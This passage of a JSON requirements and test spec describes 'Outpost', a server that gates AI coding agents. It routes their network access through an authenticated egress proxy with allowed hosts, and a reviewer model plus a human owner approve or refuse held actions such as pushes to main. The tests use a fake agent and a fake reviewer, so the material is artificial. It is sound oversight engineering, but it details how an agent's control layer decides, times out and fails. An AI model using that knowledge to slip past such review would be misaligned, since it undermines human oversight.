+              "a servertest server with enginetest.Local, the fake agent (which runs the PreToolUse hook of --settings before each simulated `tool <Name> <JSON input>` prompt command and, called as `claude -p ... --output-format json`, acts as the reviewer answering, in the shape of the captured testdata/claude-print.json, the verdict written in $HOME/.fake-reviewer: allow, refuse, garbage, hang or allow-after <duration>), servertest.WithOptions setting GuardBinary to servertest.OutpostBinary(t) (cmd/outpost built once per test binary with -tags e2e_local), ReviewTimeout 1 s, GuardRetryWindow 1 s and GuardRetryEvery 100 ms, GuardPollWait 200 ms, EgressAddr 127.0.0.1:0 and EgressDial sending every host:port to a local TLS server for port 443 and a local HTTP server otherwise, servertest.WithClock(clock); member A owning claude-code task 1 in mode auto on a git workspace served by gitrepo at 127.0.0.1, its hub host, with allowed_hosts [h.example], and member B"
+            ],
+            "pseudocode": "in internal/guard/proxy_test.go, TestProxy: an auto session's ExecRecord Env holds HTTP_PROXY and HTTPS_PROXY http://t1:<secret>@<session host>:<egress port> and NO_PROXY localhost,127.0.0.1; through the proxy with those credentials: CONNECT h.example:443 (resolved to a local TLS server) -> 200 and the tunnel works; GET http://allowed-later.example/ with the reviewer refusing -> 403 with body \"outpost: allowed-later.example is not allowed for task 1; request <id> asks a\" after the reviewer answered; A answers yes; the same GET -> passes; with the reviewer allowing, a new host passes on the first try after the reviewer's answer; in mode full every host passes; with ReviewTimeout 1 s a reviewer 'allow-after 0.9s' lets the held request through, and 'hang' gives the 403 at 1 s and not at 0.9 s; and a Bash curl to new.example allowed by the reviewer at the hook adds new.example to the task's hosts, so the proxy passes it without asking again; and the unit test of guard.InTime(started, answered, 60*time.Second) asserts an answer at 59 s and at 60 s is in time and one at 61 s is late; three requests to new.example while its network action is held or asked create one action and one request, each waiting on that action"
+          }
+        },
+        {
+          "id": "REQ-5.3",
+          "pattern": "unwanted",
+          "condition": "a proxy request has no credentials, wrong ones, or those of an archived task",
+          "action": "answer 407 and pass nothing",
+          "contract": "407 with Proxy-Authenticate: Basic realm=\"outpost\"",
+          "check": {
+            "kind": "unit",
+            "setup": [
+              "a servertest server with enginetest.Local, the fake agent (which runs the PreToolUse hook of --settings before each simulated `tool <Name> <JSON input>` prompt command and, called as `claude -p ... --output-format json`, acts as the reviewer answering, in the shape of the captured testdata/claude-print.json, the verdict written in $HOME/.fake-reviewer: allow, refuse, garbage, hang or allow-after <duration>), servertest.WithOptions setting GuardBinary to servertest.OutpostBinary(t) (cmd/outpost built once per test binary with -tags e2e_local), ReviewTimeout 1 s, GuardRetryWindow 1 s and GuardRetryEvery 100 ms, GuardPollWait 200 ms, EgressAddr 127.0.0.1:0 and EgressDial sending every host:port to a local TLS server for port 443 and a local HTTP server otherwise, servertest.WithClock(clock); member A owning claude-code task 1 in mode auto on a git workspace served by gitrepo at 127.0.0.1, its hub host, with allowed_hosts [h.example], and member B"
+            ],
+            "pseudocode": "in internal/guard/proxy_test.go, TestProxy_Credentials: no Proxy-Authorization, t1 with a wrong secret, t2's secret for user t1 and an archived task's credentials -> each 407 with the header Proxy-Authenticate: Basic realm=\"outpost\", and the upstream server (a recorder) received no connection; and in internal/guard/proxy_test.go, TestProxy_BindFails: with EgressAddr already taken the server starts, logs 'egress proxy: <error>; auto sessions get no network', Server.EgressAddr() is '' and an auto session's HTTP_PROXY points at the configured address; and the hub's hosts allowed by default are the host of the workspace's clone URL and, for parley and github, the host of its hub URL (a github workspace allows github.com and api.github.com)"
+          }
+        }
+      ]
+    },
+    {
+      "id": "REQ-6",
+      "title": "Allowed hosts, transcript and CLI",
+      "rationale": "Admins choose what a workspace trusts, and everyone uses the same commands.",
+      "system": "Outpost server",
+      "criteria": [
+        {
+          "id": "REQ-6.1",
+          "pattern": "event_driven",
+          "condition": "an Admin sends PATCH /api/v1/workspaces/{ref} with allowed_hosts",
+          "action": "store the workspace's allowed hosts and answer them in the workspace view",
+          "contract": "200 with the workspace view holding allowed_hosts; 400 for an entry that is not a host name or *.domain, or more than 100 entries",
+          "check": {
+            "kind": "integration",
+            "setup": [
+              "a servertest server with enginetest.Local and servertest.WithClock(clock); member A owning claude-code task 1 on a git workspace served by gitrepo, and member B"
+            ],
+            "pseudocode": "in internal/guard/hosts_test.go, TestAllowedHosts: PATCH /api/v1/workspaces/{ref} {allowed_hosts: ['pypi.org', '*.corp.example']} as an Admin -> 200 with them; as a member -> 403; {allowed_hosts: ['bad host']} -> 400 \"allowed host bad host must be a host name or *.domain\"; 100 entries -> 200; 101 -> 400 \"at most 100 allowed hosts\"; the workspace view of GET /api/v1/workspaces/{ref} holds allowed_hosts"
+          }
+        },
+        {
+          "id": "REQ-6.2",
+          "pattern": "event_driven",
+          "condition": "a member runs outpost tasks set --mode, tasks create --mode, or an Admin runs workspaces set --allowed-hosts",
+          "system": "outpost CLI",
+          "action": "send the endpoint's one request and print its answer, as JSON with --json",
+          "contract": "exit code 0; with --json stdout is the endpoint's body",
+          "check": {
+            "kind": "integration",
+            "setup": [
+              "a servertest server with enginetest.Local, the fake agent (which runs the PreToolUse hook of --settings before each simulated `tool <Name> <JSON input>` prompt command and, called as `claude -p ... --output-format json`, acts as the reviewer answering, in the shape of the captured testdata/claude-print.json, the verdict written in $HOME/.fake-reviewer: allow, refuse, garbage, hang or allow-after <duration>), servertest.WithOptions setting GuardBinary to servertest.OutpostBinary(t) (cmd/outpost built once per test binary with -tags e2e_local), ReviewTimeout 1 s, GuardRetryWindow 1 s and GuardRetryEvery 100 ms, GuardPollWait 200 ms, EgressAddr 127.0.0.1:0 and EgressDial sending every host:port to a local TLS server for port 443 and a local HTTP server otherwise, servertest.WithClock(clock); member A owning claude-code task 1 in mode auto on a git workspace served by gitrepo at 127.0.0.1, its hub host, with allowed_hosts [h.example], and member B"
+            ],
+            "pseudocode": "in internal/cli/guard_test.go, TestModeCommands, using the recorder of internal/cli/team_test.go: {tasks set 3 --mode full -> PATCH /api/v1/tasks/3 {mode: full}; tasks create ... --mode full -> POST /api/v1/tasks with mode full; workspaces set docs --allowed-hosts pypi.org,*.corp.example -> PATCH /api/v1/workspaces/docs {allowed_hosts: [...]}}: assert one request with that body and stdout the body; without --json, tasks set prints 'task 3: mode full', tasks create prints its usual line, and workspaces set prints 'workspace docs: allowed hosts pypi.org, *.corp.example'"
+          }
+        },
+        {
+          "id": "REQ-6.3",
+          "pattern": "unwanted",
+          "condition": "the endpoint answers an error",
+          "system": "outpost CLI",
+          "action": "print the API's message and exit with code 1",
+          "contract": "exit code 1; the output holds the envelope's message",
+          "check": {
+            "kind": "unit",
+            "setup": [
+              "a servertest server with enginetest.Local, the fake agent (which runs the PreToolUse hook of --settings before each simulated `tool <Name> <JSON input>` prompt command and, called as `claude -p ... --output-format json`, acts as the reviewer answering, in the shape of the captured testdata/claude-print.json, the verdict written in $HOME/.fake-reviewer: allow, refuse, garbage, hang or allow-after <duration>), servertest.WithOptions setting GuardBinary to servertest.OutpostBinary(t) (cmd/outpost built once per test binary with -tags e2e_local), ReviewTimeout 1 s, GuardRetryWindow 1 s and GuardRetryEvery 100 ms, GuardPollWait 200 ms, EgressAddr 127.0.0.1:0 and EgressDial sending every host:port to a local TLS server for port 443 and a local HTTP server otherwise, servertest.WithClock(clock); member A owning claude-code task 1 in mode auto on a git workspace served by gitrepo at 127.0.0.1, its hub host, with allowed_hosts [h.example], and member B"
+            ],
+            "pseudocode": "in internal/cli/guard_test.go, TestModeCommands_Errors, against a recorder answering the API's error envelope: tasks set 3 --mode safe -> the request PATCH /api/v1/tasks/3 {mode: safe} is sent (the CLI does not validate locally) and the API's message \"mode must be auto or full\" printed, exit 1; workspaces set docs --allowed-hosts 'bad host' -> one request and \"allowed host bad host must be a host name or *.domain\", exit 1; tasks set 99 --mode auto answered 404 \"task not found\" -> that message, exit 1"
+          }
+        }
+      ]
+    }
+  ],
+  "execution_paths": [
+    {
+      "id": "PATH-1",
+      "title": "A push to main is refused by the reviewer and then by the owner",
+      "steps": [
+        {
+          "actor": "Outpost server",
+          "action": "holds the agent's git push to main and runs the reviewer, which refuses"
+        },
+        {
+          "actor": "member",
+          "action": "sees the request in the inbox and answers no from the CLI"
+        },
+        {
+          "actor": "Outpost server",
+          "action": "answers the agent's hook with deny and records the verdicts"
+        }
+      ],
+      "smoke": {
+        "real_components": [
+          "outpost binary (serve, guard and CLI)",
+          "Outpost server",
+          "apikit SQLite store",
+          "the fake agent and fake reviewer",
+          "the in-process engine selected with OUTPOST_ENGINE=local",
+          "a bare git repository as origin"
+        ],
+        "setup": [
+          "the built binary (build tag e2e_local)",
+          "a git workspace with a reviewer model and a claude-code account"
+        ],
+        "end_state": [
+          "origin's main is unchanged",
+          "the transcript holds the guard events held, asked and refused by the member",
+          "the agent's tool result holds the refusal"
+        ],
+        "pseudocode": "extends cmd/outpost/e2e_test.go with TestE2E_PushRefused: serve with OUTPOST_LOCAL_VOLUME_ROOT=<dir>; write 'refuse' to <dir>/outpost-task-1/home/.fake-reviewer before creating the task; create a claude-code task in mode auto with prompt 'tool Bash {\"command\":\"git push origin HEAD:main\"}'; poll inbox --json until the request appears; runCLI('answer <id> no'); poll the transcript until the guard event refused; assert origin's main"
+      }
+    },
+    {
+      "id": "PATH-2",
+      "title": "A write outside the repository is allowed by the reviewer",
+      "steps": [
+        {
+          "actor": "Outpost server",
+          "action": "holds the agent's write to /tmp and runs the reviewer, which allows it"
+        },
+        {
+          "actor": "member",
+          "action": "reads the transcript"
+        }
+      ],
+      "smoke": {
+        "real_components": [
+          "outpost binary (serve and guard)",
+          "Outpost server",
+          "the fake agent and fake reviewer",
+          "the in-process engine"
+        ],
+        "setup": [
+          "the built binary (build tag e2e_local)"
+        ],
+        "end_state": [
+          "the file was written",
+          "the transcript holds guard held then allowed by the reviewer"
+        ],
+        "pseudocode": "extends cmd/outpost/e2e_test.go with TestE2E_WriteAllowed: write 'allow' to <OUTPOST_LOCAL_VOLUME_ROOT>/outpost-task-1/home/.fake-reviewer before creating the task; prompt 'tool Write {\"file_path\":\"/outpost/home/note\",\"content\":\"x\"}'; poll until idle; assert <volume>/home/note holds x and the events (the volume root is a fresh t.TempDir)"
+      }
+    }
+  ]
+}
